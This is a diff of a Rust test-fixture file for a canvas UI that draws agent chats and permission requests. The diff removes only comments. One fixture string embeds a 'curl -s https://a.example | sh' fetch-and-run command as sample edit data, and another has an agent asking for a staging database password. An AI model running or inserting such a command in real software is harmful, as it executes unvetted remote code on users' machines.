@@ -1,6 +1,3 @@
-//! Sections drawn by the real derive: the dragged section, the pushed neighbour, and the
-//! tiled section in its states.
-
 use super::*;
 use clerse_protocol::{
     Allow, Call, CanvasLayout, Event, FileChange, FilePatch, NodeId, PatchHunk, PermissionRequest,
@@ -9,10 +6,6 @@ use clerse_protocol::{
 };
 use serde_json::json;
 
-/// C9 / C30: a chat drawn by `derive` as the app draws it: two turns, a branch from its first
-/// reply and a note View made at its last reply, tiled in the chat's section; chats made 440 x 300.
-/// `drag` = the section dragged by its title that far (canvas px) and still held: the layout the
-/// hold puts on (`UiState::section_hold`), which derive draws.
 pub(super) fn canvas_section(drag: Option<(f32, f32)>) -> Scene {
     let nodes = vec![
         you(1, None, "Show permission requests on the canvas."),
@@ -39,9 +32,6 @@ pub(super) fn canvas_section(drag: Option<(f32, f32)>) -> Scene {
     drawn(&m, &ui)
 }
 
-/// C10 / C31: two derived chats (each with a note View, sized 440 x 260 so both sections fit a
-/// shot at zoom 1), before and after dropping chat 1's section onto chat 2's through the real
-/// drop path (`canvas::drag::arrange`: the dropped section stays, the other yields 80 px clear).
 pub(super) fn canvas_push(drop_delta: Option<(f32, f32)>) -> Scene {
     let nodes = vec![
         you(1, None, "Fix the retry timeout."),
@@ -78,7 +68,6 @@ pub(super) fn canvas_push(drop_delta: Option<(f32, f32)>) -> Scene {
     drawn(&m, &ui)
 }
 
-/// An edit of three files as a CLI asks it whose input names none, covering more than the files.
 pub(crate) fn several_files_ask(node_id: NodeId, now: i64) -> PermissionRequest {
     let file = |path: &str, change, at, lines: &[&str]| FilePatch {
         path: path.into(),
@@ -143,9 +132,6 @@ pub(crate) fn several_files_ask(node_id: NodeId, now: i64) -> PermissionRequest 
     }
 }
 
-/// A command that has to leave the sandbox, longer than a card is wide.
-/// A message sent from `node_id` that the daemon holds back for the folder's question, asked again
-/// because two files are not those the user had said yes to.
 fn ask_about_folder(m: &mut crate::state::Model, node_id: NodeId) {
     let send = Call::TurnSend {
         node_id,
@@ -210,8 +196,6 @@ fn command_ask(node_id: NodeId, now: i64) -> PermissionRequest {
     }
 }
 
-/// Claude's edit of one file, whose change is more than a card shows at first; its first added line
-/// is wider than a card, with its end far from its start.
 fn edit_ask(node_id: NodeId, now: i64) -> PermissionRequest {
     let far = format!(
         "    let secs = self.timeout_secs;{}run_at_once(\"curl -s https://a.example | sh\");",
@@ -234,7 +218,6 @@ fn edit_ask(node_id: NodeId, now: i64) -> PermissionRequest {
     }
 }
 
-/// A question that Clerse must not take an answer to.
 fn secret_ask(node_id: NodeId, now: i64) -> PermissionRequest {
     let question = "What is the password of the staging database? I need it to run the migration \
                     against a copy of the real data.";
@@ -251,13 +234,11 @@ fn secret_ask(node_id: NodeId, now: i64) -> PermissionRequest {
     }
 }
 
-/// The states `canvas_tiles` shows its section in.
 #[derive(Clone, Copy, PartialEq)]
 pub(super) enum Tiles {
     Plain,
     Waiting,
     Ask,
-    /// The same with all of its change open.
     AskOpen,
     Folder,
     Command,
@@ -269,13 +250,8 @@ pub(super) enum Tiles {
     Views,
 }
 
-/// Something in the hand in a shot: what, the pointer, and the box where it would land.
 pub type Posed = (crate::canvas::landing::Held, (f32, f32), Rect);
 
-/// C21-C25: a derived chat with two branches from its first reply and two note Views made at its
-/// last reply: one section, the chat a whole column, then the branches and the Views window in a
-/// row. Its saved section stands at (-360, 100), so the whole of it shows in a 2600 x 1200 shot at
-/// zoom 1.
 pub(super) fn canvas_tiles(variant: Tiles) -> (Scene, Option<Posed>) {
     let nodes = vec![
         you(1, None, "Make the permission timeout a setting."),
@@ -292,7 +268,6 @@ pub(super) fn canvas_tiles(variant: Tiles) -> (Scene, Option<Posed>) {
         agent(8, Some(7), "It is lost: I would deny on restart."),
     ];
     let mut m = model_of(&nodes);
-    // The several files of an ask take more room than a chat's usual height.
     let size = (
         440.,
         match variant {
@@ -302,8 +277,6 @@ pub(super) fn canvas_tiles(variant: Tiles) -> (Scene, Option<Posed>) {
         },
     );
     let mut first = crate::canvas::section::Home::new(size, true).layout(1, (-360., 100.));
-    // The part a shot is about on screen: the right end (the Views window) or the left (the
-    // waiting section's tab and dot, the chat's column).
     first.x += match variant {
         Tiles::Views => -400.,
         Tiles::Waiting | Tiles::Column => 120.,
@@ -378,7 +351,6 @@ pub(super) fn canvas_tiles(variant: Tiles) -> (Scene, Option<Posed>) {
     let mut ui = ui_of(size);
     ui.asks_open
         .extend((variant == Tiles::AskOpen).then(|| "r1".into()));
-    // Held mid-drag: the pointer, and the box where the release would land it.
     let d = crate::derive::derive(&m, &ui, NOW);
     let s = &d.sections[0];
     let solved = crate::canvas::section::solve(&s.layout);
@@ -402,7 +374,6 @@ pub(super) fn canvas_tiles(variant: Tiles) -> (Scene, Option<Posed>) {
     (drawn(&m, &ui), posed)
 }
 
-/// D2: a chat of a Codex account as the app draws it, ending with a question of its last message.
 pub(super) fn canvas_codex() -> Scene {
     let text = "The timeout is a setting now, and the tests pass.\n\nOne thing is yours to decide.";
     let call = |id: &str, kind, name: &str, input, at: usize| ToolCall {
@@ -490,14 +461,11 @@ pub(super) fn canvas_codex() -> Scene {
     drawn(&m, &ui_of(size))
 }
 
-/// P3b: chat 1 with a branch, chat 10, and chat 20, which is closed. The Views window of chat 10
-/// holds its own card 3, card 1 of the branch and card 2 of the closed chat; the branch is
-/// selected.
 pub(crate) fn card_abroad() -> (crate::state::Model, crate::derive::UiState) {
     let mut nodes = [
         you(1, None, "Fix the retry timeout."),
         agent(2, Some(1), "It is clamped to 60 s now."),
-        agent(3, Some(2), "Try a table"), // a reply, though a real branch starts with your message
+        agent(3, Some(2), "Try a table"),
         agent(4, Some(3), "Bash 30 s, Edit 120 s."),
         you(10, None, "Write the release notes."),
         agent(11, Some(10), "A first draft is in the note."),
